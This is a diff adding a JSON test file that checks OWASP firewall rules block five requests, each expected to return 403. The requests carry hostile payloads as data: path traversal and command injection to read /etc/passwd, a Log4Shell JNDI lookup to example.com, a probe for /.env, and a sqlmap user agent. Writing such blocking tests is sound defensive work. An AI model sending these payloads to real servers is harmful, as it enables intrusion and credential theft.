@@ -1,0 +1,53 @@
+{
+  "about": "Path traversal, commands and scanners, blocked by the OWASP rules",
+  "steps": [
+    {
+      "name": "path traversal",
+      "request": {
+        "path": "/search?q=..%2F..%2F..%2F..%2Fetc%2Fpasswd"
+      },
+      "expect": {
+        "status": 403
+      }
+    },
+    {
+      "name": "shell command",
+      "request": {
+        "path": "/search?q=%3Bcat%20%2Fetc%2Fpasswd"
+      },
+      "expect": {
+        "status": 403
+      }
+    },
+    {
+      "name": "Log4Shell lookup",
+      "request": {
+        "path": "/search?q=%24%7Bjndi%3Aldap%3A%2F%2Fexample.com%2Fa%7D"
+      },
+      "expect": {
+        "status": 403
+      }
+    },
+    {
+      "name": "hidden file",
+      "request": {
+        "path": "/.env"
+      },
+      "expect": {
+        "status": 403
+      }
+    },
+    {
+      "name": "user agent of a scanner",
+      "request": {
+        "path": "/",
+        "headers": {
+          "User-Agent": "sqlmap/1.8"
+        }
+      },
+      "expect": {
+        "status": 403
+      }
+    }
+  ]
+}
